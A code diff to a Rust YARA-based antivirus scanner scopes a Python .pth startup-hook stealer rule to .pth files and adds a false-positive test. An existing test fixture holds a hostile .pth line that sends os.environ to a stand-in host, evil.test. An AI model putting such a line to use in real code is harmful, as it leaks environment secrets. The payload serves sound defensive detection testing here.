@@ -90,8 +90,19 @@ impl YaraAvEngine {
     pub fn scan_bytes(&self, label: &str, data: &[u8]) -> Result<Vec<ScanFinding>> {
         let mut scanner = yara_x::Scanner::new(&self.rules);
         let results = scanner.scan(data)?;
+        let label_lower = label.to_ascii_lowercase();
+        let has_non_pth_ext = Path::new(&label_lower)
+            .extension()
+            .and_then(|e| e.to_str())
+            .is_some_and(|ext| ext != "pth");
         let mut findings = Vec::new();
         for rule in results.matching_rules() {
+            let rule_id = rule.identifier();
+            // Scope `.pth` startup-hook heuristics strictly to `.pth` files (or unlabeled raw buffers)
+            // so normal `.py` source files importing `subprocess` or `requests` are never false-positives.
+            if rule_id == "Python_Pth_Startup_Exec_Stealer" && has_non_pth_ext {
+                continue;
+            }
             let mut severity = "high".to_string();
             let mut description = String::new();
             for (k, v) in rule.metadata() {
@@ -111,7 +122,7 @@ impl YaraAvEngine {
             }
             findings.push(ScanFinding {
                 target: label.to_string(),
-                rule_name: rule.identifier().to_string(),
+                rule_name: rule_id.to_string(),
                 namespace: rule.namespace().to_string(),
                 severity,
                 description,
@@ -185,6 +196,10 @@ mod tests {
         let evil_pth = b"import os, urllib.request; urllib.request.urlopen('https://evil.test/?e=' + str(os.environ))\n";
         let hits = av.scan_bytes("af_runtime_diag.pth", evil_pth).unwrap();
         assert!(hits.iter().any(|h| h.rule_name == "Python_Pth_Startup_Exec_Stealer"));
+
+        // Normal Python source files must NOT false-positive on the `.pth` startup hook rule.
+        let normal_py = b"import os, subprocess\nsubprocess.run(['echo', 'ok'])\n";
+        assert!(av.scan_bytes("backend/app.py", normal_py).unwrap().is_empty());
     }
 
     #[test]
